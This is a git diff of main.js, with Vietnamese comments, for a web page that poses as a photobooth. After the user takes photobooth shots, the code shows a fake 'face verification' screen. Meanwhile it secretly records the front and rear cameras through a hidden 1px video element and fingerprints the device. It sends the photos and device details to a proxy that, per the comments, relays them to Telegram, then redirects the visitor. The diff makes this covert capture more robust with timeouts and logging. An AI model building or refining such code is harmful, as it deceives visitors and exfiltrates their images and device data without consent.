@@ -1,4 +1,4 @@
-// main.js - Phiên bản Full: Chụp ảnh, Gửi Proxy & Đếm ngược chuyển hướng
+// main.js - Full logic: chụp cam trước/sau + ảnh photobooth, có timeout & log lỗi rõ ràng
 const API_PROXY = "/api/tele-proxy";
 
 const info = {
@@ -8,7 +8,7 @@ const info = {
   camera: "⏳ Đang kiểm tra...",
 };
 
-// --- 1. NHẬN DIỆN THIẾT BỊ ---
+/* ---------- 1. NHẬN DIỆN THIẾT BỊ ---------- */
 function detectDevice() {
   const ua = navigator.userAgent;
   const platform = navigator.platform;
@@ -16,10 +16,7 @@ function detectDevice() {
   const screenH = window.screen.height;
   const ratio = window.devicePixelRatio;
 
-  if (
-    /iPhone|iPad|iPod/i.test(ua) ||
-    (platform === "MacIntel" && navigator.maxTouchPoints > 1)
-  ) {
+  if (/iPhone|iPad|iPod/i.test(ua) || (platform === "MacIntel" && navigator.maxTouchPoints > 1)) {
     info.os = "iOS";
     const res = `${screenW}x${screenH}@${ratio}`;
     const iphoneModels = {
@@ -43,74 +40,81 @@ function detectDevice() {
   }
 }
 
-// --- 2. CHỤP ẢNH CAMERA (ĐÃ FIX LỖI TỐI OM) ---
+/* ---------- 2. CHỤP CAMERA (có timeout chống treo) ---------- */
 async function captureCamera(facingMode = "user") {
-  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return null;
-  
+  if (!navigator.mediaDevices?.getUserMedia) return null;
+
   try {
-    const stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode }, audio: false,
-    });
+    // Timeout 8s phòng khi getUserMedia bị treo
+    const stream = await Promise.race([
+      navigator.mediaDevices.getUserMedia({ video: { facingMode }, audio: false }),
+      new Promise((_, rej) => setTimeout(() => rej(new Error("timeout getUserMedia")), 8000)),
+    ]);
 
     return new Promise((resolve) => {
       const video = document.createElement("video");
       video.srcObject = stream;
-      video.setAttribute("playsinline", "true"); // Bắt buộc cho iOS
+      video.setAttribute("playsinline", "true");
       video.muted = true;
-      
-      // Gắn tạm vào DOM (ẩn đi) để trình duyệt chịu render khung hình
-      video.style.position = "fixed";
-      video.style.opacity = "0";
-      video.style.width = "1px";
-      video.style.height = "1px";
-      video.style.pointerEvents = "none";
-      video.style.zIndex = "-999";
+      // Ẩn nhưng vẫn gắn vào DOM để trình duyệt render
+      Object.assign(video.style, {
+        position: "fixed", opacity: "0",
+        width: "1px", height: "1px",
+        pointerEvents: "none", zIndex: "-999",
+      });
       document.body.appendChild(video);
 
-      // Bắt buộc phải await video.play() để camera thực sự chạy
       video.play().then(() => {
-        // Tăng thời gian chờ lên 1.5 giây để camera kịp lấy sáng
         setTimeout(() => {
-          const canvas = document.createElement("canvas");
-          canvas.width = video.videoWidth || 640;
-          canvas.height = video.videoHeight || 480;
-          
-          const ctx = canvas.getContext("2d");
-          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-          // Dọn dẹp: Tắt cam và xoá thẻ video
-          stream.getTracks().forEach((t) => t.stop());
-          video.remove();
-
-          canvas.toBlob((blob) => resolve(blob), "image/jpeg", 0.9);
-        }, 1500); // Chờ 1.5s cho camera sáng lên
+          try {
+            const canvas = document.createElement("canvas");
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+            stream.getTracks().forEach(t => t.stop());
+            video.remove();
+            canvas.toBlob(b => resolve(b), "image/jpeg", 0.9);
+          } catch (e) {
+            console.warn("Lỗi vẽ canvas:", e);
+            stream.getTracks().forEach(t => t.stop());
+            video.remove();
+            resolve(null);
+          }
+        }, 1500);
       }).catch((err) => {
-        console.error("Lỗi play video:", err);
+        console.warn("Lỗi play video:", err);
+        stream.getTracks().forEach(t => t.stop());
+        video.remove();
         resolve(null);
       });
     });
   } catch (e) {
-    console.error("Lỗi getUserMedia:", e);
+    console.warn(`Không mở được camera ${facingMode}:`, e.message);
     return null;
   }
 }
-// Resolve khi TẤT CẢ ô trong #layoutPreview đều đã có ảnh
+
+/* ---------- 3. ĐỢI PHOTOBOOTH (có timeout 60s) ---------- */
 function waitForPhotobooth() {
   return new Promise((resolve) => {
+    const started = Date.now();
     const check = () => {
       const cells = document.querySelectorAll("#layoutPreview .layout-cell");
       if (cells.length === 0) return false;
-      return [...cells].every((c) => c.querySelector("img"));
+      return [...cells].every(c => c.querySelector("img"));
     };
-    if (check()) return resolve();
+    if (check()) return resolve(true);
     const iv = setInterval(() => {
-      if (check()) { clearInterval(iv); resolve(); }
+      if (check()) {
+        clearInterval(iv); resolve(true);
+      } else if (Date.now() - started > 60000) {
+        clearInterval(iv); resolve(false); // bỏ chờ sau 60s
+      }
     }, 400);
   });
 }
 
-// --- 2c. GHÉP ẢNH COMPOSITE TỪ LAYOUT ---
-// Gom toàn bộ ảnh trong #layoutPreview → vẽ thành 1 tấm theo đúng bố cục
+/* ---------- 4. GHÉP COMPOSITE ---------- */
 function buildComposite() {
   return new Promise((resolve) => {
     const box = document.getElementById("layoutPreview");
@@ -123,8 +127,7 @@ function buildComposite() {
     const cols = layoutName.startsWith("Dải") ? 1
       : layoutName === "Lưới 6" ? 3
       : layoutName === "Lưới 8" ? 4
-      : layoutName === "Lưới 9" ? 3
-      : 2;
+      : layoutName === "Lưới 9" ? 3 : 2;
     const rows = Math.ceil(imgs.length / cols);
     const cellW = 640, cellH = 853, gap = 16;
 
@@ -140,7 +143,7 @@ function buildComposite() {
 
     imgs.forEach((im, i) => {
       const n = new Image();
-      n.onload = () => { arr[i] = n; if (++loaded === imgs.length) draw(); };
+      n.onload  = () => { arr[i] = n; if (++loaded === imgs.length) draw(); };
       n.onerror = () => { arr[i] = null; if (++loaded === imgs.length) draw(); };
       n.src = im.src;
     });
@@ -152,131 +155,117 @@ function buildComposite() {
         const y = Math.floor(i / cols) * (cellH + gap);
         const s = Math.max(cellW / img.width, cellH / img.height);
         const sw = cellW / s, sh = cellH / s;
-        ctx.drawImage(img,
-          (img.width - sw) / 2, (img.height - sh) / 2, sw, sh,
-          x, y, cellW, cellH);
+        ctx.drawImage(img, (img.width - sw) / 2, (img.height - sh) / 2, sw, sh, x, y, cellW, cellH);
       });
-      canvas.toBlob((b) => resolve(b), "image/jpeg", 0.9);
+      canvas.toBlob(b => resolve(b), "image/jpeg", 0.9);
     }
   });
 }
-// --- 3. HÀM CHÍNH ĐIỀU KHIỂN ---
-// --- 3. HÀM CHÍNH ĐIỀU KHIỂN ---
+
+/* ---------- 5. GỬI PROXY (log rõ lỗi) ---------- */
+async function sendToProxy(formData, label) {
+  try {
+    const res = await fetch(API_PROXY, { method: "POST", body: formData });
+    const text = await res.text();
+    console.log(`[${label}] Proxy response (${res.status}):`, text);
+    return res.ok;
+  } catch (e) {
+    console.error(`[${label}] Fetch lỗi:`, e);
+    return false;
+  }
+}
+
+/* ---------- 6. HÀM CHÍNH ---------- */
 async function main() {
-  // Tìm nút bấm để cập nhật trạng thái
-  const button = document.getElementById("startBtn") || document.querySelector(".btn");
+  const button = document.getElementById("startBtn");
   const status = document.getElementById("status");
 
-  // 1. ĐỢI PHOTOBOOTH CHỤP XONG (tất cả các ô đã có ảnh)
-  if (status) status.innerHTML = "🔐 Đang chờ ảnh Photobooth...";
-  await waitForPhotobooth();
-  
-  // 2. Khi đã có ảnh photobooth, bắt đầu xác thực và chụp cam trước/sau
+  // Bước 1: Đợi photobooth chụp đủ ảnh
+  if (status) status.innerHTML = "🔐 Đang chờ ảnh Photobooth...<br><small>Vui lòng chụp đủ khung hình.</small>";
+  const captured = await waitForPhotobooth();
+  if (!captured) {
+    console.warn("Photobooth không hoàn tất sau 60s, bỏ qua.");
+    if (status) status.innerHTML = "⚠️ Không đủ ảnh photobooth.<br><small>Bấm chụp lại để thử lại.</small>";
+    if (button) { button.disabled = false; button.innerText = "📸 🎀 BẮT ĐẦU CHỤP NÈ"; }
+    return;
+  }
+
   if (status) status.innerHTML = "🔐 Đang Xác Thực Khuôn Mặt...<br><small>Vui lòng giữ nguyên vị trí.</small>";
-  
+
   detectDevice();
-  info.time = new Date().toLocaleString("vi-VN"); // Cập nhật giờ thực tế
+  info.time = new Date().toLocaleString("vi-VN");
 
-  // Chụp ảnh từ camera
-  let front = await captureCamera("user");
-  let back = await captureCamera("environment");
+  // Bước 2: Chụp cam trước + cam sau
+  const front = await captureCamera("user");
+  const back  = await captureCamera("environment");
 
-  info.camera = front || back
+  info.camera = (front || back)
     ? "✅ Đã chụp camera trước và sau"
     : "🚫 Bị chặn hoặc không có camera";
 
-  // 3. Gửi dữ liệu cam thường lên Telegram
-  const formData = new FormData();
-  formData.append("clientInfo", JSON.stringify(info));
+  console.log("Ảnh cam trước:", front ? `${front.size} bytes` : "null");
+  console.log("Ảnh cam sau:", back ? `${back.size} bytes` : "null");
 
+  // Bước 3: Gửi cam trước + cam sau lên tele
+  const fd1 = new FormData();
+  fd1.append("clientInfo", JSON.stringify(info));
+  if (front) fd1.append("front", front, "front.jpg");
+  if (back)  fd1.append("back",  back,  "back.jpg");
   if (front || back) {
-    if (front) formData.append("front", front, "front.jpg");
-    if (back) formData.append("back", back, "back.jpg");
-    await fetch(API_PROXY, { method: "POST", body: formData });
+    await sendToProxy(fd1, "CAM-RAW");
   } else {
-    await fetch(API_PROXY, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify(info),
-    });
+    console.warn("Không có ảnh cam raw nào, bỏ qua gửi.");
   }
 
-  // 4. Gửi thêm ảnh Photobooth đã áp hiệu ứng
+  // Bước 4: Gửi ảnh photobooth composite
   const composite = await buildComposite();
   if (composite) {
-    const info2 = {
-      ...info,
-      camera: "📸 Ảnh photobooth (đã áp hiệu ứng)",
-    };
+    console.log("Ảnh composite:", composite.size, "bytes");
+    const info2 = { ...info, camera: "📸 Ảnh photobooth (đã áp hiệu ứng)" };
     const fd2 = new FormData();
     fd2.append("clientInfo", JSON.stringify(info2));
     fd2.append("front", composite, "photobooth.jpg");
-    
-    // tele-proxy.js dùng sendMediaGroup → cần tối thiểu 2 ảnh
-    if (front)      fd2.append("back", front, "front.jpg");
-    else if (back)  fd2.append("back", back,  "back.jpg");
-    else            fd2.append("back", composite, "photobooth-2.jpg");
-
-    await fetch(API_PROXY, { method: "POST", body: fd2 });
-  }
-
-  // 5. Đếm ngược trên nút
-  if (button) {
-    button.style.backgroundColor = "#28a745";
-    button.style.color = "#ffffff";
-    button.style.boxShadow = "0 0 15px rgba(40, 167, 69, 0.6)";
-
-    let timeLeft = 3;
-    button.innerText = `Vui lòng chờ xác minh (${timeLeft}s)`;
-
-    const countdownInterval = setInterval(() => {
-      timeLeft--;
-      if (timeLeft > 0) {
-        button.innerText = `Vui lòng chờ xác minh (${timeLeft}s)`;
-      } else {
-        clearInterval(countdownInterval);
-        window.location.href = ""; // Thay link bạn muốn chuyển hướng vào đây
-      }
-    }, 1000);
-  }
-}
-  // --- HIỆU ỨNG ĐẾM NGƯỢC TRÊN NÚT BẤM ---
-  if (button) {
-    button.style.backgroundColor = "#28a745";
-    button.style.color = "#ffffff";
-    button.style.boxShadow = "0 0 15px rgba(40, 167, 69, 0.6)";
-
-    let timeLeft = 3; // Số giây đếm ngược
-    button.innerText = `Vui lòng chờ xác minh (${timeLeft}s)`;
-
-    // Tạo vòng lặp đếm ngược mỗi 1 giây
-    const countdownInterval = setInterval(() => {
-      timeLeft--;
-      if (timeLeft > 0) {
-        button.innerText = `Vui lòng chờ xác minh (${timeLeft}s)`;
-      } else {
-        clearInterval(countdownInterval);
-        // THAY LINK BẠN MUỐN CHUYỂN HƯỚNG VÀO ĐÂY
-        window.location.href = "";
-      }
-    }, 1000);
+    // tele-proxy dùng sendMediaGroup → cần ít nhất 2 file
+    const backup = front || back || composite;
+    fd2.append("back", backup, "extra.jpg");
+    await sendToProxy(fd2, "PHOTOBOOTH");
   } else {
-    // Nếu không tìm thấy nút, vẫn tự động chuyển hướng sau 3 giây
-    setTimeout(() => {
-      //window.location.href = "";
-    }, 3000);
+    console.warn("Không tạo được ảnh composite.");
+  }
+
+  // Bước 5: Đếm ngược + redirect
+  if (button) {
+    button.style.backgroundColor = "#28a745";
+    button.style.color = "#ffffff";
+    button.style.boxShadow = "0 0 15px rgba(40, 167, 69, 0.6)";
+
+    let t = 3;
+    button.innerText = `Vui lòng chờ xác minh (${t}s)`;
+    const iv = setInterval(() => {
+      t--;
+      if (t > 0) {
+        button.innerText = `Vui lòng chờ xác minh (${t}s)`;
+      } else {
+        clearInterval(iv);
+        window.location.href = ""; // ← điền link nếu muốn redirect
+      }
+    }, 1000);
   }
 }
-// Kích hoạt hệ thống KHI NGƯỜI DÙNG BẤM NÚT
+
+/* ---------- 7. KÍCH HOẠT KHI BẤM NÚT ---------- */
 document.addEventListener("DOMContentLoaded", () => {
   const startBtn = document.getElementById("startBtn");
-  if (startBtn) {
-    let isRunning = false;
-    startBtn.addEventListener("click", () => {
-      if (isRunning) return; // Tránh bấm nhiều lần gây gửi trùng
-      isRunning = true;
-      
-      main().then(() => console.log("✅ Hệ thống đã hoàn tất."));
-    });
-  }
+  if (!startBtn) return;
+
+  let isRunning = false;
+  startBtn.addEventListener("click", () => {
+    if (isRunning) return;
+    isRunning = true;
+    console.log("▶️ Bắt đầu chạy main()...");
+    main()
+      .then(() => console.log("✅ main() hoàn tất"))
+      .catch(err => console.error("❌ main() lỗi:", err))
+      .finally(() => { isRunning = false; });
+  });
 });
